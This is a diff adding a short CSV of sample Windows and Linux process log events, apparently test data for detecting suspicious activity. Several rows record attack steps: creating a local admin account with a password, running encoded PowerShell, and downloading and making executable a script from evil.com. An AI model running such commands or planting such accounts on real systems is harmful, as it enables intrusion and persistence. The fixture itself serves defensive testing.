@@ -1,0 +1,7 @@
+timestamp,source,event_type,user,command,message
+2026-04-02 10:05:00,Windows,process,bob,New-LocalUser admin1 -Password P@ss,Created new local user admin1
+2026-04-02 10:06:00,Windows,process,bob,net localgroup administrators admin1 /add,Added admin1 to administrators
+2026-04-02 10:03:00,Windows,process,bob,powershell -enc ZW5jb2RlZA==,Executed encoded PowerShell command
+2026-04-02 08:30:00,Windows,process,alice,notepad.exe report.txt,Opened report file
+2026-04-02 03:20:00,Linux,process,mallory,wget http://evil.com/payload.sh,Downloaded external script
+2026-04-02 03:22:00,Linux,process,mallory,chmod +x payload.sh,Made script executable
